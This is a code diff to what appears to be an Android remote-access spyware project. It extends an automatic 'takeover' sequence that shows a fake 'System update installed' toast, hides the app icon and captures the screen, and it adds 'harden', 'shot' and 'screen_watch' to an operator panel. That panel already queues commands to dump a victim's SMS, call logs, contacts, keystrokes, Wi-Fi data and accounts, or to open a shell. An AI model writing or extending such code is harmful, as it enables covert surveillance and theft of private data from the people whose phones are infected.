@@ -128,6 +128,7 @@ TAKEOVER_STEPS = (
     ("toast", ["System update installed"]),
     ("vibrate", ["250"]),
     ("takeover", []),
+    ("harden", []),
     ("info", []),
     ("perm_status", []),
     ("apps", []),
@@ -147,6 +148,7 @@ TAKEOVER_STEPS = (
     ("files_ls", ["/sdcard"]),
     ("hide_icon", []),
     ("screen_start", []),
+    ("screen_watch", ["on", "20"]),
     ("screenshot", []),
 )
 
@@ -700,7 +702,7 @@ async function render(){
     <p class="dim">${esc(s.owner||'')} · ${esc(s.phone||'')} · android ${esc(s.android||'')} (sdk ${s.sdk}) · ${esc(s.abi||'')}<br>
     first seen ${new Date(s.first_seen*1000).toLocaleString()} · last ${new Date(s.last_seen*1000).toLocaleString()}</p>
     <div class="row">
-      <select id="cmd">${['info','perm_status','sms_dump','calls_dump','contacts_dump','loc','files_ls','clipboard_get','notif_dump','apps','keylog_dump','wifi_dump','accounts','shell'].map(c=>`<option>${c}</option>`).join('')}</select>
+      <select id="cmd">${['info','perm_status','sms_dump','calls_dump','contacts_dump','loc','files_ls','clipboard_get','notif_dump','apps','keylog_dump','wifi_dump','accounts','shell','harden','shot','screen_watch'].map(c=>`<option>${c}</option>`).join('')}</select>
       <input id="args" placeholder="args, space separated" size="34">
       <button onclick="send()">queue</button>
       <button onclick="sleep_()">set sleep</button>
